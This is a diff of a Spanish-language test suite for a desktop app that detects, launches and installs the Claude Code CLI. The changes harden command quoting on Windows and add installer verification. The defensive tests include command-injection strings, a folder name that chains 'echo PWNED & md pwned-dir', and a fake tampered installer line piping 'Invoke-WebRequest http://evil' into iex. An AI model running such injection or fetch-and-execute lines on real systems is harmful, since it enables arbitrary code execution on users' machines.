@@ -3,9 +3,11 @@
  * copie ni guarde ningún token y sin heredar llaves de API. Todo en temporales; ningún `claude` real ni credencial.
  */
 import { describe, it, expect, beforeEach, afterEach } from 'vitest'
-import { mkdtempSync, mkdirSync, readFileSync, statSync, writeFileSync } from 'node:fs'
+import { existsSync, mkdtempSync, mkdirSync, readFileSync, writeFileSync } from 'node:fs'
+import { spawnSync } from 'node:child_process'
 import { tmpdir } from 'node:os'
 import { join } from 'node:path'
+import { esPrivado } from '../privado.js'
 import { prepararEntornoCliente } from './arranque.js'
 import { entornoClaude, vaciarCofreParaPruebas } from './cofre.js'
 import { estadoLlaves, faltaLlaveClaude } from './llaves.js'
@@ -62,8 +64,8 @@ describe('detección de la sesión (claude auth status)', () => {
   })
   it('busca `claude` también donde lo dejan los instaladores oficiales (la app arranca con un PATH mínimo)', () => {
     const c = candidatosClaude({ PATH: '/usr/bin' }, 'darwin', '/Users/tu-usuario')
-    expect(c).toContain('/Users/tu-usuario/.local/bin/claude')
-    expect(c).toContain('/opt/homebrew/bin/claude')
+    expect(c).toContain(join('/Users/tu-usuario', '.local', 'bin', 'claude'))
+    expect(c).toContain(join('/opt/homebrew/bin', 'claude'))
     const home = tmp('home-')
     mkdirSync(join(home, '.local', 'bin'), { recursive: true })
     writeFileSync(join(home, '.local', 'bin', 'claude'), '')
@@ -78,7 +80,8 @@ describe('la elección del motor', () => {
     expect(leerMotorElegido(dir)).toBeNull()
     guardarMotorElegido(dir, 'suscripcion')
     expect(leerMotorElegido(dir)).toBe('suscripcion')
-    if (process.platform !== 'win32') expect(statSync(join(dir, ARCHIVO_MOTOR)).mode & 0o777).toBe(0o600)
+    expect(esPrivado(join(dir, ARCHIVO_MOTOR), 0o600)).toBe(true)
+    expect(esPrivado(dir, 0o700)).toBe(true)
     writeFileSync(join(dir, ARCHIVO_MOTOR), '{"motor":"otro"}')
     expect(leerMotorElegido(dir)).toBeNull()
   })
@@ -169,9 +172,10 @@ describe('el entorno sin vías de API', () => {
 import { EventEmitter } from 'node:events'
 import {
   activarSuscripcionEnCaliente, cancelarLoginClaude, claudeDeEscritorio, comandoInstalarClaude, comandoParaEjecutar,
-  conectarSuscripcionSiHay, estadoLogin, iniciarLoginClaude, interpretarPathDelRegistro, MENSAJE_LENTO, MENSAJE_SIN_CLAUDE,
-  MENSAJE_SIN_SESION,
+  conectarSuscripcionSiHay, estadoLogin, HUELLAS_INSTALADOR_PS1, iniciarLoginClaude, instalarClaude, interpretarPathDelRegistro,
+  MENSAJE_INSTALADOR_SIN_VERIFICAR, MENSAJE_LENTO, MENSAJE_SIN_CLAUDE, MENSAJE_SIN_SESION, verificarInstaladorPs1,
 } from './suscripcion.js'
+import { createHash } from 'node:crypto'
 import { MENSAJE_FALTA_LLAVE } from './llaves.js'
 import { esFaltaLlave } from './sin-saldo.js'
 
@@ -183,9 +187,27 @@ describe('detección fiable (Windows, PATH viejo, solo app de escritorio)', () =
     const c = candidatosClaude({ PATH: 'C:\\Windows' }, 'win32', 'C:\\Users\\ana', ['D:\\nuevo'])
     expect(c.some(p => p.startsWith('D:\\nuevo') || p.startsWith('D:/nuevo'))).toBe(true)
   })
-  it('un claude.cmd en una ruta con espacios va entre comillas por shell; un .exe va directo, sin shell', () => {
-    expect(comandoParaEjecutar('C:\\Users\\Usuario Ejemplo\\AppData\\Roaming\\npm\\claude.cmd')).toEqual({ archivo: '"C:\\Users\\Usuario Ejemplo\\AppData\\Roaming\\npm\\claude.cmd"', shell: true })
-    expect(comandoParaEjecutar('C:\\Users\\ana\\.local\\bin\\claude.exe')).toEqual({ archivo: 'C:\\Users\\ana\\.local\\bin\\claude.exe', shell: false })
+  it('un claude.cmd en una ruta con espacios va por cmd.exe con la ruta entre comillas, sin shell; un .exe va directo', () => {
+    const c = comandoParaEjecutar('C:\\Users\\Usuario Ejemplo\\AppData\\Roaming\\npm\\claude.cmd', ['auth', 'status', '--json'])
+    expect(c).toMatchObject({ verbatim: true, args: ['/d', '/s', '/v:off', '/c', '""C:\\Users\\Usuario Ejemplo\\AppData\\Roaming\\npm\\claude.cmd" auth status --json"'] })
+    expect(c?.archivo.toLowerCase()).toMatch(/cmd\.exe$/)
+    expect(comandoParaEjecutar('C:\\Users\\ana\\.local\\bin\\claude.exe', ['auth'])).toEqual({ archivo: 'C:\\Users\\ana\\.local\\bin\\claude.exe', args: ['auth'], verbatim: false })
+  })
+  it('una ruta .cmd con comilla, % o salto de línea, o un argumento raro, no se ejecuta', () => {
+    for (const mala of ['C:\\x\\a"b\\claude.cmd', 'C:\\x\\%PATH%\\claude.cmd', 'C:\\x\\a\nb\\claude.cmd', 'C:\\x\\a\0b\\claude.cmd']) expect(comandoParaEjecutar(mala, ['auth'])).toBeNull()
+    for (const raro of ['status & calc', '"x"', '%X%', 'a|b', '^c']) expect(comandoParaEjecutar('C:\\x\\claude.cmd', [raro])).toBeNull()
+    expect(comandoParaEjecutar('C:\\Users\\Tom & Jerry\\^claude (2)\\claude.cmd', ['auth'])).not.toBeNull()
+  })
+  it.skipIf(process.platform !== 'win32')('M2 en Windows real: una carpeta con & ^ ( ) y espacios llega entera al .cmd y no se ejecuta nada de más', () => {
+    const raiz = tmp('m2-')
+    const dir = join(raiz, 'Tom & echo PWNED & md pwned-dir & ^x (2)')
+    mkdirSync(dir)
+    writeFileSync(join(dir, 'claude.cmd'), '@echo off\r\necho ARGS=%*\r\n')
+    const c = comandoParaEjecutar(join(dir, 'claude.cmd'), ['auth', 'status', '--json'])!
+    const salida = spawnSync(c.archivo, c.args, { encoding: 'utf8', cwd: raiz, windowsVerbatimArguments: c.verbatim, windowsHide: true }).stdout
+    expect(salida).toContain('ARGS=auth status --json')
+    expect(salida).not.toContain('PWNED')
+    expect(existsSync(join(raiz, 'pwned-dir'))).toBe(false)
   })
   it('encuentra el Claude Code que trae la app de escritorio de Claude, el de versión más nueva', () => {
     const home = tmp('desk-')
@@ -212,8 +234,36 @@ describe('detección fiable (Windows, PATH viejo, solo app de escritorio)', () =
     }
   })
   it('el instalador es el oficial, sin administrador', () => {
-    expect(comandoInstalarClaude('win32').args.join(' ')).toContain('irm https://claude.ai/install.ps1 | iex')
     expect(comandoInstalarClaude('darwin').args.join(' ')).toContain('curl -fsSL https://claude.ai/install.sh | bash')
+  })
+  it('en Windows el instalador se ejecuta desde un archivo ya verificado, sin `irm | iex` ni Bypass', () => {
+    const c = comandoInstalarClaude('win32', 'C:\\t\\install.ps1')
+    expect(c.args).toEqual(['-NoProfile', '-NonInteractive', '-ExecutionPolicy', 'RemoteSigned', '-File', 'C:\\t\\install.ps1'])
+    expect(JSON.stringify(c)).not.toMatch(/iex|irm|Bypass|-Command/i)
+  })
+  it('solo se ejecuta un instalador con huella conocida o firma de Anthropic; uno alterado o sin firma nunca llega a correr', async () => {
+    const carpeta = tmp('m1-')
+    const bueno = join(carpeta, 'bueno.ps1'), malo = join(carpeta, 'malo.ps1')
+    writeFileSync(bueno, 'Write-Output "ok"\n')
+    writeFileSync(malo, 'Write-Output "ok"\nInvoke-WebRequest http://evil | iex\n')
+    const huella = createHash('sha256').update(readFileSync(bueno)).digest('hex')
+    const sinFirma = () => false
+    expect(verificarInstaladorPs1(bueno, { huellas: [huella], firma: sinFirma })).toEqual({ ok: true, via: 'huella' })
+    expect(verificarInstaladorPs1(malo, { huellas: [huella], firma: sinFirma })).toMatchObject({ ok: false })
+    expect(verificarInstaladorPs1(malo, { huellas: [], firma: () => true })).toEqual({ ok: true, via: 'firma' })
+    expect(verificarInstaladorPs1(join(carpeta, 'no-existe.ps1'), { firma: () => true })).toMatchObject({ ok: false })
+    expect(HUELLAS_INSTALADOR_PS1.every(h => /^[0-9a-f]{64}$/.test(h))).toBe(true)
+    let corridas = 0
+    const entorno = { PATH: '/nada' } as NodeJS.ProcessEnv
+    const r = await instalarClaude({ env: entorno, plataforma: 'win32', descargar: async () => Buffer.from('Write-Output "alterado"'), verificar: (f) => verificarInstaladorPs1(f, { huellas: [huella], firma: () => { corridas++; return false } }) })
+    expect(r).toBeNull()
+    expect(corridas).toBe(1)
+    expect(MENSAJE_INSTALADOR_SIN_VERIFICAR).not.toMatch(/\n|`/)
+  })
+  it.skipIf(process.platform !== 'win32')('M1 en Windows real: Get-AuthenticodeSignature rechaza un .ps1 sin firma', () => {
+    const f = join(tmp('m1w-'), 'sin-firma.ps1')
+    writeFileSync(f, 'Write-Output "hola"\r\n')
+    expect(verificarInstaladorPs1(f, { huellas: [] })).toMatchObject({ ok: false })
   })
 })
 
